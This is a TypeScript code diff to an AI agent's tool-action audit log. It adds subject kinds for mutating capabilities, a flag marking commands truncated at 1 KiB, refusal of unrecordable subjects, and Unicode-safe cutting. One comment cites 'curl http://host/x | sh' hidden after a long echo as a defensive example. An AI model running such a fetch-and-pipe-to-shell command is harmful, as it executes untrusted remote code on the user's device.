@@ -21,6 +21,7 @@ import type {
   RepositoryId,
   RunId,
 } from "@mymandev/protocol";
+import type { MutatingCapability } from "@mymandev/permissions";
 import { isRecordablePathText } from "./tool-call-record.ts";
 
 /**
@@ -45,10 +46,38 @@ export const TOOL_ACTION_SUBJECT_KINDS = Object.freeze([
 export type ToolActionSubjectKind = (typeof TOOL_ACTION_SUBJECT_KINDS)[number];
 
 /**
+ * The subject kind that a tool of each mutating capability declares
+ * (`CAPABILITY_MUTATES` and `MUTATING_CAPABILITIES` of
+ * `@mymandev/permissions`), which the tool registry holds every such tool
+ * to (`createToolRegistry` in `tools/tool-dispatcher.ts`): a shell names a
+ * command, and a write, a commit, and a push name a path. The table is
+ * total over the mutating capabilities, so a capability that becomes
+ * mutating does not compile until its kind is chosen.
+ *
+ * A commit and a push name no command and no file of their own, and
+ * `TOOL_ACTION_SUBJECT_KINDS` has no value that fits them. They declare
+ * `path` all the same, and the path is the part of the working tree that
+ * the action covers, `.` for the whole repository, as a tool call's path
+ * names the repository's top-level folder (`tool-call-record.ts`). A kind
+ * of their own was the other choice: its subject would say nothing that
+ * the record's `repositoryId` does not already say, and every reader would
+ * have to learn a value whose text is empty of information, so the one
+ * rule for every action on files is kept instead.
+ */
+export const MUTATING_SUBJECT_KINDS = Object.freeze({
+  "repo.write": "path",
+  "git.commit": "path",
+  "git.push": "path",
+  "terminal.execute": "command",
+} as const satisfies Record<MutatingCapability, ToolActionSubjectKind>);
+
+/**
  * The most of a command's text that a record holds: its first 1 KiB,
  * counted in the bytes of UTF-8 and cut without splitting a character
- * (Project Manager decision of 2026-12-07). The command's output is never
- * recorded, and neither is a file's content.
+ * (Project Manager decision of 2026-12-07). A record whose subject was cut
+ * says so (`subjectTruncated`), so that a long command is never read as the
+ * short one it begins with. The command's output is never recorded, and
+ * neither is a file's content.
  */
 export const MAX_RECORDED_COMMAND_BYTES = 1024;
 
@@ -57,7 +86,27 @@ export const MAX_RECORDED_COMMAND_BYTES = 1024;
  * the enforcement point allowed the call and before the tool runs (#36,
  * #37, Project Manager decision of 2026-12-07). It holds IDs, the tool's
  * name, its capability, what the action acts on, and the time: never a
- * file's content, a command's output, an answer, or an absolute path.
+ * file's content, a command's output, or an answer.
+ *
+ * A `command` subject may hold a secret. It is the text that the agent
+ * typed, recorded as it is up to `MAX_RECORDED_COMMAND_BYTES`, so it may
+ * hold absolute paths, the person's home directory, a token or password
+ * given on a command line or in an environment variable, and content that a
+ * heredoc writes into a file. That is the point of the record: a line that
+ * did not say what was about to run would be worth nothing. What protects it
+ * is the file and not its content: the folder and the files are the owner's
+ * only (0o700 and 0o600), on Windows they inherit the access rules of the
+ * local data folder in the person's own profile under `%LOCALAPPDATA%`,
+ * which no roaming profile copies, and nothing in these files leaves the
+ * device yet. What a `command` subject may hold is an input to the upload
+ * slice of #37, which decides what may travel to the server. A `path`
+ * subject is never absolute: the dispatcher and the recorder both hold it to
+ * the lexical path rules.
+ *
+ * A `path` subject is the path that the call named, as those rules read it,
+ * recorded before the repository's folder resolves and before anything is
+ * opened. A reader must read it as the named target of an action that was
+ * about to be tried, never as the file that changed.
  */
 export interface ToolActionRecord {
   readonly kind: "tool_action_started";
@@ -71,12 +120,22 @@ export interface ToolActionRecord {
    * What the action acts on: for `path`, the path relative to the
    * repository's top-level folder in POSIX form, as it passed
    * `parseRepositoryPath`; for `command`, the first
-   * `MAX_RECORDED_COMMAND_BYTES` of the command's text. Null when the
-   * input names no subject that can be recorded, for example a path that
-   * the lexical path rules refuse; the tool then refuses the call itself,
-   * so nothing is written and no shell starts.
+   * `MAX_RECORDED_COMMAND_BYTES` of the command's text. The dispatcher
+   * writes no record without a subject: a call whose subject does not come
+   * out as text that may be recorded is refused before the action, and
+   * nothing runs. The field stays nullable for a reader of the files
+   * written before that rule.
    */
   readonly subject: string | null;
+  /**
+   * Whether `subject` is only the beginning of what the action acts on,
+   * because the text was longer than `MAX_RECORDED_COMMAND_BYTES`. Only a
+   * command's text is cut, so it is false for every `path` subject and for
+   * a record without a subject. Without it a command of 40 KiB and the 1
+   * KiB command that it begins with would write the same line, and
+   * `echo <1 KiB>; curl http://host/x | sh` would read as a harmless echo.
+   */
+  readonly subjectTruncated: boolean;
   readonly runId: RunId;
   readonly agentId: AgentId;
   /** The repository of the allowed request. */
@@ -87,19 +146,23 @@ export interface ToolActionRecord {
 }
 
 /**
- * What a subject's text gives: the text to record (null for an input that
- * names none), or a refusal, after which the dispatcher refuses the call
- * (`record_failed`) and the action does not run.
+ * What a subject's text gives: the text to record, which is never empty, or
+ * a refusal, after which the dispatcher refuses the call (`record_failed`,
+ * recorded as `record_refused`) and the action does not run. There is no
+ * third answer: a subject that does not come out is a refusal, never a
+ * record without a subject. Whether a tool has a subject at all is said by
+ * the tool, not by its input (`recordSubject` of `defineTool`).
  */
 export type ToolActionSubjectText =
-  | { readonly ok: true; readonly subject: string | null }
+  | {
+      readonly ok: true;
+      readonly subject: string;
+      /** Whether the subject is only the beginning of the text given. */
+      readonly truncated: boolean;
+    }
   | { readonly ok: false };
 
 const REFUSED: ToolActionSubjectText = Object.freeze({ ok: false } as const);
-const NO_SUBJECT: ToolActionSubjectText = Object.freeze({
-  ok: true,
-  subject: null,
-} as const);
 
 /**
  * The two high bits of a UTF-8 continuation byte, `10xxxxxx`, which is never
@@ -113,11 +176,22 @@ function continues(byte: number | undefined): boolean {
   return byte !== undefined && (byte & CONTINUATION_BITS) === CONTINUATION;
 }
 
+/** A Unicode combining mark, which belongs to the character before it. */
+const COMBINING_MARK = /^\p{M}/u;
+
 /**
  * The longest prefix of `text` that fits in `max` bytes of UTF-8, cut
- * without splitting a character: the cut steps back over the continuation
- * bytes of a character that the bound would split. `text` must be
+ * without splitting a character and without changing the last character it
+ * keeps: the cut steps back over the continuation bytes of a character that
+ * the bound would split, and then, while the first character left out is a
+ * combining mark, over the character that the mark belongs to as well. A cut
+ * between `e` and U+0301 would otherwise record `ae` for `ae` with an acute
+ * accent, a character that the command does not hold. `text` must be
  * well-formed UTF-16, so that UTF-8 loses nothing of it.
+ *
+ * Stepping back can leave nothing, for a text of nothing but combining
+ * marks; the subject is then refused, since no truthful prefix of it can be
+ * recorded.
  */
 function cutToBytes(text: string, max: number): string {
   const bytes = Buffer.from(text, "utf8");
@@ -128,17 +202,26 @@ function cutToBytes(text: string, max: number): string {
   while (end > 0 && continues(bytes[end])) {
     end -= 1;
   }
-  return bytes.toString("utf8", 0, end);
+  let kept = bytes.toString("utf8", 0, end);
+  while (kept !== "" && COMBINING_MARK.test(text.slice(kept.length))) {
+    const characters = [...kept];
+    characters.pop();
+    kept = characters.join("");
+  }
+  return kept;
 }
 
 /**
  * The subject of an action's record: the text as it is recorded, or a
- * refusal.
+ * refusal, after which the action does not run.
  *
- * - No text, or empty text: no subject (null). The tool refuses such a call
- *   itself, so no action follows a record without a subject.
- * - A command is cut to `MAX_RECORDED_COMMAND_BYTES`; a path is given whole,
- *   for the recorder to validate against the lexical path rules.
+ * - No text, empty text, or anything that is not text: refused. A tool
+ *   that declares a subject acts on the device, so an action whose subject
+ *   is not known is never recorded and never happens.
+ * - A command is cut to `MAX_RECORDED_COMMAND_BYTES`, and `truncated` says
+ *   whether it was; a path is given whole,
+ *   which the dispatcher has already held to the lexical path rules and the
+ *   recorder validates again.
  * - Text that may not be recorded (`isRecordablePathText`: a lone
  *   surrogate, which UTF-8 cannot hold, or a Unicode format character
  *   `\p{Cf}`, a bidi override or a zero-width character, which would show a
@@ -153,10 +236,7 @@ export function recordableSubject(
   kind: ToolActionSubjectKind,
   text: string | null,
 ): ToolActionSubjectText {
-  if (typeof text !== "string" || text === "") {
-    return NO_SUBJECT;
-  }
-  if (!text.isWellFormed()) {
+  if (typeof text !== "string" || text === "" || !text.isWellFormed()) {
     return REFUSED;
   }
   const subject =
@@ -164,5 +244,10 @@ export function recordableSubject(
   if (subject === "" || !isRecordablePathText(subject)) {
     return REFUSED;
   }
-  return Object.freeze({ ok: true, subject } as const);
+  // Only a command's text is cut, so a path is never truncated.
+  return Object.freeze({
+    ok: true,
+    subject,
+    truncated: subject !== text,
+  } as const);
 }
